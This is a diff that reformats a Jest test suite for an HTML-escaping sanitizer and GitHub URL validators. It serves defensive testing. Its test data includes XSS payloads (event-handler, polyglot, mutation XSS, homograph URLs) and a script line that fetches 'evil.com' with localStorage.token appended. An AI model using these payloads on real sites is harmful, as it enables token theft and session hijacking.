@@ -3,13 +3,22 @@
  */
 
 import { describe, it, expect } from '@jest/globals';
-import { escapeHtml, unescapeHtml, sanitizeImageUrl, sanitizeObject, sanitizeActivity, sanitizeRepository } from '../shared/sanitize.js';
+import {
+  escapeHtml,
+  unescapeHtml,
+  sanitizeImageUrl,
+  sanitizeObject,
+  sanitizeActivity,
+  sanitizeRepository,
+} from '../shared/sanitize.js';
 import { isValidGitHubUrl, isValidGitHubAuthUrl, isValidApiUrl } from '../shared/security.js';
 
 describe('HTML Sanitization', () => {
   describe('escapeHtml', () => {
     it('should escape HTML special characters', () => {
-      expect(escapeHtml('<script>alert("xss")</script>')).toBe('&lt;script&gt;alert(&quot;xss&quot;)&lt;/script&gt;');
+      expect(escapeHtml('<script>alert("xss")</script>')).toBe(
+        '&lt;script&gt;alert(&quot;xss&quot;)&lt;/script&gt;'
+      );
       expect(escapeHtml('Test & <test>')).toBe('Test &amp; &lt;test&gt;');
       expect(escapeHtml("It's a 'test'")).toBe('It&#039;s a &#039;test&#039;');
     });
@@ -28,10 +37,10 @@ describe('HTML Sanitization', () => {
       const maliciousTitles = [
         '<img src=x onerror=alert(1)>',
         '<script>fetch("evil.com?token="+localStorage.token)</script>',
-        '"><script>alert(document.cookie)</script>'
+        '"><script>alert(document.cookie)</script>',
       ];
 
-      maliciousTitles.forEach(title => {
+      maliciousTitles.forEach((title) => {
         const sanitized = escapeHtml(title);
         // Tags should be escaped
         expect(sanitized).not.toContain('<script>');
@@ -69,7 +78,9 @@ describe('HTML Sanitization', () => {
 
   describe('unescapeHtml', () => {
     it('should unescape HTML entities back to original characters', () => {
-      expect(unescapeHtml('&lt;script&gt;alert(&quot;xss&quot;)&lt;/script&gt;')).toBe('<script>alert("xss")</script>');
+      expect(unescapeHtml('&lt;script&gt;alert(&quot;xss&quot;)&lt;/script&gt;')).toBe(
+        '<script>alert("xss")</script>'
+      );
       expect(unescapeHtml('Test &amp; &lt;test&gt;')).toBe('Test & <test>');
       expect(unescapeHtml('It&#039;s a &#039;test&#039;')).toBe("It's a 'test'");
     });
@@ -90,10 +101,10 @@ describe('HTML Sanitization', () => {
         'Test & <test>',
         "It's a 'test'",
         '& < > " \'',
-        'Normal text without special chars'
+        'Normal text without special chars',
       ];
 
-      originalStrings.forEach(str => {
+      originalStrings.forEach((str) => {
         const escaped = escapeHtml(str);
         const unescaped = unescapeHtml(escaped);
         expect(unescaped).toBe(str);
@@ -127,10 +138,10 @@ describe('HTML Sanitization', () => {
       const validUrls = [
         'https://avatars.githubusercontent.com/u/123456',
         'https://github.com/avatar.png',
-        'https://raw.githubusercontent.com/user/repo/main/image.png'
+        'https://raw.githubusercontent.com/user/repo/main/image.png',
       ];
 
-      validUrls.forEach(url => {
+      validUrls.forEach((url) => {
         expect(sanitizeImageUrl(url)).toBe(url);
       });
     });
@@ -190,7 +201,9 @@ describe('HTML Sanitization', () => {
 
     it('should reject domain lookalikes', () => {
       // githubusercontent.com is actually a valid GitHub domain, should be allowed
-      expect(sanitizeImageUrl('https://githubusercontent.com/image.png')).toBe('https://githubusercontent.com/image.png');
+      expect(sanitizeImageUrl('https://githubusercontent.com/image.png')).toBe(
+        'https://githubusercontent.com/image.png'
+      );
       // But domains that just contain 'github' should be rejected
       expect(sanitizeImageUrl('https://xgithub.com/avatar.png')).toBe('');
       expect(sanitizeImageUrl('https://github-evil.com/avatar.png')).toBe('');
@@ -216,7 +229,7 @@ describe('HTML Sanitization', () => {
       const obj = {
         title: '<script>alert(1)</script>',
         description: 'Safe description',
-        author: '<img src=x onerror=alert(1)>'
+        author: '<img src=x onerror=alert(1)>',
       };
 
       const sanitized = sanitizeObject(obj, ['title', 'author']);
@@ -229,7 +242,7 @@ describe('HTML Sanitization', () => {
     it('should create a new object without modifying original', () => {
       const original = {
         name: '<script>test</script>',
-        value: 'safe'
+        value: 'safe',
       };
 
       const sanitized = sanitizeObject(original, ['name']);
@@ -241,7 +254,7 @@ describe('HTML Sanitization', () => {
 
     it('should handle fields that do not exist in object', () => {
       const obj = {
-        existing: '<b>text</b>'
+        existing: '<b>text</b>',
       };
 
       const sanitized = sanitizeObject(obj, ['existing', 'nonexistent']);
@@ -252,7 +265,7 @@ describe('HTML Sanitization', () => {
 
     it('should handle empty fields array', () => {
       const obj = {
-        unsafe: '<script>alert(1)</script>'
+        unsafe: '<script>alert(1)</script>',
       };
 
       const sanitized = sanitizeObject(obj, []);
@@ -270,7 +283,7 @@ describe('HTML Sanitization', () => {
       const obj = {
         field1: '<a>',
         field2: '<b>',
-        field3: '<c>'
+        field3: '<c>',
       };
 
       const sanitized = sanitizeObject(obj, ['field1', 'field2', 'field3']);
@@ -285,7 +298,7 @@ describe('HTML Sanitization', () => {
         name: '<script>',
         count: 42,
         enabled: true,
-        data: { nested: 'value' }
+        data: { nested: 'value' },
       };
 
       const sanitized = sanitizeObject(obj, ['name']);
@@ -304,7 +317,7 @@ describe('HTML Sanitization', () => {
         author: 'evil<script>user',
         repo: 'owner/repo<img src=x>',
         authorAvatar: 'https://avatars.githubusercontent.com/u/123',
-        url: 'https://github.com/owner/repo/pull/1'
+        url: 'https://github.com/owner/repo/pull/1',
       };
 
       const sanitized = sanitizeActivity(activity);
@@ -321,7 +334,7 @@ describe('HTML Sanitization', () => {
         author: 'user',
         repo: 'owner/repo',
         authorAvatar: 'https://avatars.githubusercontent.com/u/123',
-        url: 'https://github.com/owner/repo/pull/1'
+        url: 'https://github.com/owner/repo/pull/1',
       };
 
       const sanitized = sanitizeActivity(activity);
@@ -336,7 +349,7 @@ describe('HTML Sanitization', () => {
         author: 'user',
         repo: 'owner/repo',
         authorAvatar: 'http://evil.com/avatar.png',
-        url: 'https://github.com/owner/repo/pull/1'
+        url: 'https://github.com/owner/repo/pull/1',
       };
 
       const sanitized = sanitizeActivity(activity);
@@ -354,7 +367,7 @@ describe('HTML Sanitization', () => {
         type: 'pr',
         createdAt: '2025-01-10T10:00:00Z',
         authorAvatar: 'https://avatars.githubusercontent.com/u/123',
-        url: 'https://github.com/owner/repo/pull/1'
+        url: 'https://github.com/owner/repo/pull/1',
       };
 
       const sanitized = sanitizeActivity(activity);
@@ -370,7 +383,7 @@ describe('HTML Sanitization', () => {
         author: '<i>Author</i>',
         repo: '<u>Repo</u>',
         authorAvatar: 'https://github.com/avatar.png',
-        url: 'https://github.com/test'
+        url: 'https://github.com/test',
       };
 
       const sanitized = sanitizeActivity(minimal);
@@ -386,7 +399,7 @@ describe('HTML Sanitization', () => {
       const repo = {
         fullName: 'owner/repo<script>',
         description: 'A test <img src=x onerror=alert(1)>',
-        language: 'JavaScript<script>alert(1)</script>'
+        language: 'JavaScript<script>alert(1)</script>',
       };
 
       const sanitized = sanitizeRepository(repo);
@@ -405,7 +418,7 @@ describe('HTML Sanitization', () => {
         owner: '',
         name: '',
         description: '',
-        language: ''
+        language: '',
       };
 
       const sanitized = sanitizeRepository(repo);
@@ -419,7 +432,7 @@ describe('HTML Sanitization', () => {
 
     it('should handle missing optional fields', () => {
       const repo = {
-        fullName: 'owner/repo'
+        fullName: 'owner/repo',
       };
 
       const sanitized = sanitizeRepository(repo);
@@ -434,7 +447,7 @@ describe('HTML Sanitization', () => {
     it('should preserve URL field without escaping', () => {
       const repo = {
         fullName: 'owner/repo',
-        url: 'https://github.com/owner/repo'
+        url: 'https://github.com/owner/repo',
       };
 
       const sanitized = sanitizeRepository(repo);
@@ -447,7 +460,7 @@ describe('HTML Sanitization', () => {
         fullName: 'owner/repo',
         stars: 1000,
         forks: 50,
-        isPrivate: false
+        isPrivate: false,
       };
 
       const sanitized = sanitizeRepository(repo);
@@ -481,10 +494,10 @@ describe('URL Validation', () => {
         'https://github.com/owner/repo',
         'https://github.com/owner/repo/pull/123',
         'https://github.com/owner/repo/issues/456',
-        'https://gist.github.com/user/abc123'
+        'https://gist.github.com/user/abc123',
       ];
 
-      validUrls.forEach(url => {
+      validUrls.forEach((url) => {
         expect(isValidGitHubUrl(url)).toBe(true);
       });
     });
@@ -541,7 +554,7 @@ describe('XSS Attack Scenarios', () => {
       author: 'attacker',
       repo: 'victim/repo',
       authorAvatar: 'https://avatars.githubusercontent.com/u/123',
-      url: 'https://github.com/victim/repo/pull/1'
+      url: 'https://github.com/victim/repo/pull/1',
     };
 
     const sanitized = sanitizeActivity(maliciousPR);
@@ -557,7 +570,7 @@ describe('XSS Attack Scenarios', () => {
       author: '<script>alert(document.cookie)</script>',
       repo: 'owner/repo',
       authorAvatar: 'https://avatars.githubusercontent.com/u/123',
-      url: 'https://github.com/owner/repo/pull/1'
+      url: 'https://github.com/owner/repo/pull/1',
     };
 
     const sanitized = sanitizeActivity(activity);
@@ -582,10 +595,10 @@ describe('XSS Attack Scenarios', () => {
       '<svg onload=alert(1)>',
       '<body onload=alert(1)>',
       '<iframe onload=alert(1)>',
-      '<input onfocus=alert(1) autofocus>'
+      '<input onfocus=alert(1) autofocus>',
     ];
 
-    attacks.forEach(attack => {
+    attacks.forEach((attack) => {
       const sanitized = escapeHtml(attack);
       // Tags should be escaped, preventing execution
       expect(sanitized).not.toContain('<img');
@@ -603,10 +616,10 @@ describe('XSS Attack Scenarios', () => {
     const attacks = [
       '<style>body{background:url("javascript:alert(1)")}</style>',
       '<div style="background:url(\'javascript:alert(1)\')">',
-      '<link rel="stylesheet" href="javascript:alert(1)">'
+      '<link rel="stylesheet" href="javascript:alert(1)">',
     ];
 
-    attacks.forEach(attack => {
+    attacks.forEach((attack) => {
       const sanitized = escapeHtml(attack);
       expect(sanitized).toContain('&lt;');
       expect(sanitized).not.toContain('<style>');
@@ -618,10 +631,10 @@ describe('XSS Attack Scenarios', () => {
     const attacks = [
       '&#60;script&#62;alert(1)&#60;/script&#62;',
       '&lt;script&gt;alert(1)&lt;/script&gt;',
-      '%3Cscript%3Ealert(1)%3C/script%3E'
+      '%3Cscript%3Ealert(1)%3C/script%3E',
     ];
 
-    attacks.forEach(attack => {
+    attacks.forEach((attack) => {
       const sanitized = escapeHtml(attack);
       // Should double-escape already-escaped entities
       expect(sanitized).not.toContain('<script>');
@@ -634,7 +647,7 @@ describe('XSS Attack Scenarios', () => {
       author: '" autofocus onfocus="alert(1)',
       repo: 'test/repo',
       authorAvatar: 'https://github.com/avatar.png',
-      url: 'https://github.com/test/repo'
+      url: 'https://github.com/test/repo',
     };
 
     const sanitized = sanitizeActivity(activity);
@@ -655,11 +668,11 @@ describe('XSS Attack Scenarios', () => {
   it('should handle Unicode homograph attacks in URLs', () => {
     // Using lookalike characters
     const homographAttacks = [
-      'https://gitһub.com/repo',  // Cyrillic 'һ' instead of 'h'
-      'https://github.сom/repo'    // Cyrillic 'с' instead of 'c'
+      'https://gitһub.com/repo', // Cyrillic 'һ' instead of 'h'
+      'https://github.сom/repo', // Cyrillic 'с' instead of 'c'
     ];
 
-    homographAttacks.forEach(attack => {
+    homographAttacks.forEach((attack) => {
       expect(isValidGitHubUrl(attack)).toBe(false);
     });
   });
@@ -670,7 +683,7 @@ describe('XSS Attack Scenarios', () => {
       author: '`${fetch("evil.com")}`',
       repo: 'test/repo',
       authorAvatar: 'https://github.com/avatar.png',
-      url: 'https://github.com/test/repo'
+      url: 'https://github.com/test/repo',
     };
 
     const sanitized = sanitizeActivity(activity);
@@ -691,7 +704,8 @@ describe('XSS Attack Scenarios', () => {
   });
 
   it('should prevent polyglot XSS payloads', () => {
-    const polyglot = 'javascript:/*--></title></style></textarea></script></xmp><svg/onload=\'+/"/+/onmouseover=1/+/[*/[]/+alert(1)//\'>';
+    const polyglot =
+      "javascript:/*--></title></style></textarea></script></xmp><svg/onload='+/\"/+/onmouseover=1/+/[*/[]/+alert(1)//'>";
     const sanitized = escapeHtml(polyglot);
 
     // All tags should be escaped
@@ -716,10 +730,10 @@ describe('XSS Attack Scenarios', () => {
   it('should prevent mutation XSS (mXSS)', () => {
     const mxssPayloads = [
       '<noscript><p title="</noscript><img src=x onerror=alert(1)>">',
-      '<form><math><mtext></form><form><mglyph><svg><mtext><textarea><path id="</textarea><img onerror=alert(1) src=x>">'
+      '<form><math><mtext></form><form><mglyph><svg><mtext><textarea><path id="</textarea><img onerror=alert(1) src=x>">',
     ];
 
-    mxssPayloads.forEach(payload => {
+    mxssPayloads.forEach((payload) => {
       const sanitized = escapeHtml(payload);
       // All tags should be escaped
       expect(sanitized).not.toContain('<img');
